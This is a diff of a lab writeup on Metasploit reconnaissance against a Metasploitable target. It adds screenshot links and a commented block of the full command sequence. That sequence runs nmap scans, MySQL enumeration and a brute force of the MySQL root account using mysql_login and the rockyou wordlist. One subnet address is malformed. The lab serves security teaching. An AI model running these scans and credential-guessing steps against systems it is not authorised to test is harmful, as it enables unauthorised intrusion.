@@ -24,14 +24,13 @@ Open terminal and try execute some kali linux commands
 
 Find out the ip address of the attackers system
 ## OUTPUT:
-
-
+![Alt text](img/img1.png)
 Invoke msfconsole:
 ## OUTPUT:
-
+![Alt text](img/img2.png)
 
 Type help or a question mark "?" to see the list of all available commands you can use inside msfconsole.
-
+![Alt text](img/img3.png)
 
 
 
@@ -39,28 +38,29 @@ Port Scanning:
 Following command is executed for scanning the systems on our local area network with a TCP scan (-sT) looking for open ports between 1 and 1000 (-p1-1000).
 msf >  nmap -sT 192.168.1810/24 -p1-1000  (Replace with appropriate IP Address)
 ## OUTPUT:
-
-step4:
+![Alt text](img/img4.png)
+### step4:
 use the db-nmap command to scan and save the results into Metasploit's postgresql attached database. In that way, you can use those results in the exploitation stage later.
+
 
 scan the targets with the command db_nmap as follows.
 msf > db_nmap 192.168.181.0/24
 ## OUTPUT:
-
+![Alt text](img/img5.png)
 
 
 Metasploit has a multitude of scanning modules built in. If we open another terminal, we can navigate to Metasploit's auxiliary modules and list all the scanner modules.
 cd /usr/share /metasploit-framework/modules/auxiliary
 kali > ls -l
 ## OUTPUT:
-
+![Alt text](img/img6.png)
 
 
 Search is a powerful command in Metasploit that you can use to find what you want to locate. 
 msf >search name:Microsoft type:exploit
 ## OUTPUT:
 
-
+![Alt text](img/img7.png)
 
 The info command provides information regarding a module or platform,
 
@@ -68,20 +68,19 @@ Before beginning, set up the Metasploit database by starting the PostgreSQL serv
 systemctl start postgresql
 msfdb init
 ## OUTPUT:
-
-
-
+![Alt text](img/img8.png)
+![Alt text](img/img9.png)
 
 ## MYSQL ENUMERATION
 Find the IP address of the Metasploitable machine first. Then, use the db_nmap command in msfconsole with Nmap flags to scan the MySQL database at 3306 port.
 db_nmap -sV -sC -p 3306 <metasploitable_ip_address>
 
 ## OUTPUT:
-
+![Alt text](img/img10.png)
 Use the search option to look for an auxiliary module to scan and enumerate the MySQL database.
 search type:auxiliary mysql
 ## OUTPUT:
-
+![Alt text](img/img11.png)
 
 use the auxiliary/scanner/mysql/mysql_version module by typing the module name or associated number to scan MySQL version details.
 use 11
@@ -89,18 +88,17 @@ Or:
 use auxiliary/scanner/mysql/mysql_version
 ## OUTPUT:
 
-
+![Alt text](img/img12.png)
 
 
 Use the set rhosts command to set the parameter and run the module, as follows:
 ## OUTPUT:
-
-
+![Alt text](img/img13.png)
 
 After scanning, you can also brute force MySQL root account via Metasploit's auxiliary(scanner/mysql/mysql_login) module.
 ## OUTPUT:
 
-
+![Alt text](img/img14.png)
 
 
 set the PASS_FILE parameter to the wordlist path available inside /usr/share/wordlists:
@@ -110,11 +108,57 @@ set RHOSTS <metasploitable-ip-address>
 Set BLANK_PASSWORDS to true in case there is no password set for the root account.
 set BLANK_PASSWORDS true
 ## OUTPUT:
-
-
-
+![Alt text](img/img15.png)
 
 
 
 ## RESULT:
 The Metasploit framework for reconnaissance is  examined successfully
+
+
+<!-- 
+parrot:
+ifconfig
+msfconsole
+?
+nmap -sT <metasploitable2 ip> -p1-1000
+exit
+sudo systemctl start postgresql
+sudo systemctl status postgresql
+sudo msfdb init
+msfconsole
+db_status
+db_nmap -sV <metasploitable2 ip>
+
+new terminal:
+cd /usr/share/metasploit-framework/modules/auxiliary
+ls -l
+
+In old terminal:
+search name:Microsoft type:exploit
+search iis_auth_bypass
+info auxiliary/admin/http/iis_auth_bypass
+db_nmap -sV -sC -p 3306 <METASPLOITABLE_IP>
+search type:auxiliary mysql
+use auxiliary/scanner/mysql/mysql_version
+show options
+set RHOSTS <METASPLOITABLE_IP>
+run
+back
+search auxiliary mysql_login
+use auxiliary/scanner/mysql/mysql_login
+show options
+set PASS_FILE /usr/share/wordlists/rockyou.txt
+set RHOSTS 192.168.20.132
+set BLANK_PASSWORDS true
+set VERBOSE no
+
+new terminal:
+sudo apt update
+sudo apt install wordlists
+cd /usr/share/wordlists
+sudo gzip -dk /usr/share/wordlists/rockyou.txt.gz
+
+old terminal:
+run
+-->
